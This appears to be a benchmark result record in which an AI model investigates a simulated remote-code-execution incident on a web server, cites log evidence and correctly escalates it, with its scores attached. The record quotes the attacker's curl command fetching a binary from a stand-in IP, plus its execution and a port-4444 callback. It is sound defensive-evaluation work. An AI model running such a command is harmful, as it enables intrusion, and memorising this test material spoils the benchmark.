@@ -1,0 +1,160 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "469382c56809c17b",
+  "timestamp_utc": "2026-12-28T11:42:23.744533+00:00",
+  "model_id": "workers-ai/@cf/qwen/qwen3.8-27b",
+  "model_slug": "cf-qwen-3.8-27b",
+  "model_display_name": "Qwen 3.8 27B",
+  "provider": "workers-ai",
+  "track": "autonomous_hunt",
+  "scenario_id": "ta0002_tp_webserver_lotl_script_exec",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "verdict": "escalated",
+    "confidence": 0.97,
+    "primary_entity": "app-web-07",
+    "tactic_id": "TA0002",
+    "technique_ids": [
+      "T1059.004",
+      "T1105",
+      "T1071.001",
+      "T1059"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "benign_analysis": "Strongest benign explanation tested: Could this be a legitimate software update or deployment? This fails on multiple grounds: (1) No svc-deploy involvement or deployment ticket exists per charter notes and memory; (2) The binary is a hidden dot-file (.cache_upd) in /tmp, not a standard deployment path; (3) The process tree java->sh->curl is an RCE pattern, not a deployment pattern; (4) Port 4444 is a well-known Metasploit C2 port, not a service port; (5) www-data has zero documented shell execution use cases; (6) The IP 198.51.100.120 appears in only 1 of 11 total events, confirming it is not a known internal service. All indicators point to unauthorized remote code execution.",
+    "rationale": "Confirmed RCE on app-web-07: At 14:04:12Z, the Java web worker (www-data) spawned /bin/sh executing 'curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd' (ev_ta0002_tp_002). Two seconds later, the hidden file was created (ev_ta0002_tp_003), then executed as '/tmp/.cache_upd --daemon' (ev_ta0002_tp_004). Four seconds after initial shell spawn, an outbound TCP connection to 198.51.100.120:4444 was established (ev_ta0002_tp_005) — port 4444 is a classic C2/reverse-shell port. The IP and binary are unique in the environment (1/11 events each). No deployment ticket, no svc-deploy involvement, and www-data has no legitimate shell use cases per organizational memory. This is a textbook RCE-to-C2 chain requiring immediate incident response."
+  },
+  "scores": {
+    "overall": 1.0,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 1.0,
+    "brier_score": 0.0009,
+    "soar_safety": null,
+    "soar_violation": false,
+    "tool_calls_total": 7,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 14521,
+    "completion_tokens": 2732,
+    "cached_tokens": 0,
+    "neurons": 1388.8044738769531,
+    "cost_usd": 0.01527685,
+    "api_calls": 3,
+    "latency_ms": 85793.5
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Starting investigation of app-web-07 for suspected RCE. The hypothesis is that www-data spawned a shell and fetched a binary from 198.51.100.120. I'll begin with the opening query to see the full process tree on this host in the 14:00-14:30 window."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Starting investigation of app-web-07 for suspected RCE. The hypothesis is that www-data spawned a shell and fetched a binary from 198.51.100.120. I'll begin with the opening query to see the full process tree on this host in the 14:00-14:30"
+    },
+    {
+      "turn": 1,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\"",
+        "limit": 50
+      },
+      "ok": true,
+      "row_count": 8,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_002\", \"time\": \"2026-12-27T14:04:12Z\", \"timestamp\": \"2026-12-27T14:04:12Z\", \"class_uid\": 1007, \"category_uid\": 1, \"activity_id\": 1, \"status_id\": 1, \"severity_id\": 5, \"metadata_log_source\": \"crowdstr"
+    },
+    {
+      "turn": 2,
+      "tool_name": "get_prevalence",
+      "arguments": {
+        "field": "dst_endpoint.ip",
+        "value": "198.51.100.120"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"field\": \"dst_endpoint.ip\", \"value\": \"198.51.100.120\", \"count\": 1, \"total_events\": 11, \"percentage\": 9.09, \"prevalence_pct\": 9.09, \"distinct_values\": 2, \"sample_event_ids\": [\"ev_ta0002_tp_005\"]}"
+    },
+    {
+      "turn": 2,
+      "tool_name": "get_prevalence",
+      "arguments": {
+        "field": "process.name",
+        "value": ".cache_upd"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"field\": \"process.name\", \"value\": \".cache_upd\", \"count\": 1, \"total_events\": 11, \"percentage\": 9.09, \"prevalence_pct\": 9.09, \"distinct_values\": 6, \"sample_event_ids\": [\"ev_ta0002_tp_004\"]}"
+    },
+    {
+      "turn": 2,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "app-web-07"
+      },
+      "ok": true,
+      "row_count": 8,
+      "output_preview": "{\"entity\": \"app-web-07\", \"event_count\": 8, \"first_seen\": \"2026-12-27T14:04:12Z\", \"last_seen\": \"2026-12-27T14:25:12Z\", \"log_sources\": [\"crowdstrike_edr\", \"linux_auditd\"], \"event_ids\": [\"ev_ta0002_tp_002\", \"ev_ta0002_tp_003\", \"ev_ta0002_tp_00"
+    },
+    {
+      "turn": 3,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Evidence is conclusive: (1) java spawned sh running curl to download from 198.51.100.120 (ev_ta0002_tp_002), (2) hidden file .cache_upd created in /tmp (ev_ta0002_tp_003), (3) unsigned binary executed with --daemon flag (ev_ta0002_tp_004), (4) outbound C2 connection to 198.51.100.120:4444 (ev_ta0002_tp_005). Prevalence confirms both the IP and binary are unique in the environment. No svc-deploy in"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Evidence is conclusive: (1) java spawned sh running curl to download from 198.51.100.120 (ev_ta0002_tp_002), (2) hidden file .cache_upd created in /tmp (ev_ta0002_tp_003), (3) unsigned binary executed with --daemon flag (ev_ta0002_tp_004), "
+    },
+    {
+      "turn": 3,
+      "tool_name": "submit_hunt_verdict",
+      "arguments": {
+        "verdict": "escalated",
+        "confidence": 0.97,
+        "primary_entity": "app-web-07",
+        "tactic_id": "TA0002",
+        "technique_ids": [
+          "T1059.004",
+          "T1105",
+          "T1071.001",
+          "T1059"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0002_tp_002",
+          "ev_ta0002_tp_003",
+          "ev_ta0002_tp_004",
+          "ev_ta0002_tp_005"
+        ],
+        "benign_analysis": "Strongest benign explanation tested: Could this be a legitimate software update or deployment? This fails on multiple grounds: (1) No svc-deploy involvement or deployment ticket exists per charter notes and memory; (2) The binary is a hidden dot-file (.cache_upd) in /tmp, not a standard deployment path; (3) The process tree java->sh->curl is an RCE pattern, not a deployment pattern; (4) Port 4444 is a well-known Metasploit C2 port, not a service port; (5) www-data has zero documented shell execution use cases; (6) The IP 198.51.100.120 appears in only 1 of 11 total events, confirming it is not a known internal service. All indicators point to unauthorized remote code execution.",
+        "rationale": "Confirmed RCE on app-web-07: At 14:04:12Z, the Java web worker (www-data) spawned /bin/sh executing 'curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd' (ev_ta0002_tp_002). Two seconds later, the hidden file was created (ev_ta0002_tp_003), then executed as '/tmp/.cache_upd --daemon' (ev_ta0002_tp_004). Four seconds after initial shell spawn, an outbound TCP connection to 198.51.100.120:4444 was established (ev_ta0002_tp_005) — port 4444 is a classic C2/reverse-shell port. The IP and binary are unique in the environment (1/11 events each). No deployment ticket, no svc-deploy involvement, and www-data has no legitimate shell use cases per organizational memory. This is a textbook RCE-to-C2 chain requiring immediate incident response."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
